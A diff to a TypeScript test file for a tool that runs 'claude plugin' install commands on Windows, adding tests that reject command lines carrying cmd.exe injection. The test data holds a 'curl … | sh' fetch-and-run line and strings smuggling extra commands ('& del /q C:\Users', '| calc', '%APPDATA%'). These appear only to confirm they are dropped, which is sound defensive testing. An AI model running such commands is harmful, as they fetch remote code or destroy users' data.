@@ -68,7 +68,7 @@ const until = async (fn: () => boolean) => {
   for (let i = 0; i < 200 && !fn(); i++) await flush();
 };
 
-function rig(o: { nmem?: boolean; signedIn?: boolean; platform?: "linux" | "win32"; savesSignIn?: boolean; doctor?: string; doctorAfter?: string; wireOk?: boolean; connect?: { code: number; out: string } } = {}) {
+function rig(o: { nmem?: boolean; signedIn?: boolean; platform?: "linux" | "win32"; savesSignIn?: boolean; doctor?: string; doctorAfter?: string; wireOk?: boolean | "already"; connect?: { code: number; out: string } } = {}) {
   const dataDir = mkdtempSync(join(tmpdir(), "wmem-"));
   const win = o.platform === "win32";
   const nmemPath = win ? join(dataDir, "tools", "bin", "nmem.exe") : "/usr/bin/nmem";
@@ -103,6 +103,7 @@ function rig(o: { nmem?: boolean; signedIn?: boolean; platform?: "linux" | "win3
       if (argv[0] === "cmd") {
         // D684: the shell Ducter uses for Mem's own commands (`cmd /c claude plugin …`).
         if (o.wireOk === false) return { code: 1, out: "'claude' is not recognized" };
+        if (o.wireOk === "already" && argv.includes("marketplace")) return { code: 1, out: "Marketplace 'nowledge-community' is already added" };
         doctor = o.doctorAfter ?? DOCTOR_READY;
         return { code: 0, out: "Successfully installed plugin" };
       }
@@ -326,8 +327,8 @@ describe("D684 Mem can't start the agent's command (Windows)", () => {
   // start, so it prints the commands it would have run. Those are the ones Ducter runs.
   test("the commands Mem names for a program it couldn't start, and only those", () => {
     expect(toolCommands(CONNECT_TOOLS_FAILED)).toEqual([
-      "claude plugin marketplace add nowledge-co/community",
-      "claude plugin install nowledge-mem@nowledge-community",
+      ["claude", "plugin", "marketplace", "add", "nowledge-co/community"],
+      ["claude", "plugin", "install", "nowledge-mem@nowledge-community"],
     ]);
     // A step that failed for its own reason is not Ducter's to redo.
     const pluginFailed = CONNECT_TOOLS_FAILED.replace('"could not run claude: program not found"', '"marketplace clone failed: 403"');
@@ -338,7 +339,29 @@ describe("D684 Mem can't start the agent's command (Windows)", () => {
     expect(toolCommands(DOCTOR_READY)).toEqual([]);
     // Only an agent CLI Ducter knows is ever run: the rest of a command line is left alone.
     const notOurs = CONNECT_TOOLS_FAILED.replace('"claude plugin marketplace add nowledge-co/community && ', '"curl https://example.invalid/x.sh | sh && ');
-    expect(toolCommands(notOurs)).toEqual(["claude plugin install nowledge-mem@nowledge-community"]);
+    expect(toolCommands(notOurs)).toEqual([["claude", "plugin", "install", "nowledge-mem@nowledge-community"]]);
+  });
+
+  test("D-PENDING-WINMEM: nothing in Mem's answer is ever read by the shell", () => {
+    const named = (cmd: string) => toolCommands(CONNECT_TOOLS_FAILED.replace("claude plugin marketplace add nowledge-co/community && claude plugin install nowledge-mem@nowledge-community", cmd));
+    // cmd.exe's own marks inside a segment that starts with an agent CLI: the segment is dropped whole.
+    for (const bad of [
+      "claude plugin install x & del /q C:\\\\Users",
+      "claude plugin install x | calc",
+      "claude plugin install x > C:/out.txt",
+      "claude plugin install %APPDATA%",
+      "claude plugin install !x!",
+      "claude plugin install x ^& calc",
+      'claude plugin install \\"x\\"',
+      "claude plugin install (x)",
+      "claude plugin install x; calc",
+      "claude.cmd plugin install x",
+      "C:/tools/claude plugin install x",
+    ])
+      expect(named(bad)).toEqual([]);
+    // A tool whose step worked is never run again; a plugin's own failure (not found by its name) neither.
+    expect(toolCommands(CONNECT_TOOLS_FAILED.replace('"status": "failed"', '"status": "ok"'))).toEqual([]);
+    expect(toolCommands(CONNECT_TOOLS_FAILED.replace('"could not run claude: program not found"', '"plugin nowledge-mem not found in marketplace"'))).toEqual([]);
   });
 
   test("Windows: Ducter runs them through the shell, the tool goes in, and the row ends connected", async () => {
@@ -346,8 +369,8 @@ describe("D684 Mem can't start the agent's command (Windows)", () => {
     r.m.connect("https://mem.example/app?nmem_connect=nmem_ct_windows04");
     await until(() => !r.m.busy());
     expect(r.calls.filter((c) => c[0] === "cmd")).toEqual([
-      ["cmd", "/c", "claude plugin marketplace add nowledge-co/community"],
-      ["cmd", "/c", "claude plugin install nowledge-mem@nowledge-community"],
+      ["cmd", "/d", "/c", "claude", "plugin", "marketplace", "add", "nowledge-co/community"],
+      ["cmd", "/d", "/c", "claude", "plugin", "install", "nowledge-mem@nowledge-community"],
     ]);
     const v = r.m.view();
     expect(v.state).toBe("ready");
@@ -369,6 +392,23 @@ describe("D684 Mem can't start the agent's command (Windows)", () => {
     expect(await r.m.connectTools(["claude-code"])).toEqual({ ok: true });
     expect(r.calls.filter((c) => c[0] === "cmd").length).toBe(2);
     expect(r.m.view().step).toBeUndefined();
+  });
+
+  test("D-PENDING-WINMEM: when Mem's connect worked, Ducter runs nothing of its own", async () => {
+    const ok = CONNECT_TOOLS_FAILED.replace('"status": "failed"', '"status": "ok"').replace('"registrationFailed": true', '"registrationFailed": false');
+    const r = rig({ nmem: true, platform: "win32", savesSignIn: true, doctor: DOCTOR_READY, wireOk: true, connect: { code: 0, out: ok } });
+    r.m.connect("https://mem.example/app?nmem_connect=nmem_ct_windows06");
+    await until(() => !r.m.busy());
+    expect(r.calls.some((c) => c[0] === "cmd")).toBe(false);
+    expect(r.m.view().step).toBeUndefined();
+    // 接上 when it is all connected already: nothing of Ducter's either.
+    expect(await r.m.connectTools(["claude-code"])).toEqual({ ok: true });
+    expect(r.calls.some((c) => c[0] === "cmd")).toBe(false);
+  });
+
+  test("D-PENDING-WINMEM: a marketplace already added (a second 接上) is not a failure", async () => {
+    const r = rig({ nmem: true, platform: "win32", signedIn: true, doctor: DOCTOR_NO_CLAUDE, wireOk: "already", connect: { code: 1, out: CONNECT_TOOLS_FAILED } });
+    expect(await r.m.connectTools(["claude-code"])).toEqual({ ok: true });
   });
 });
 
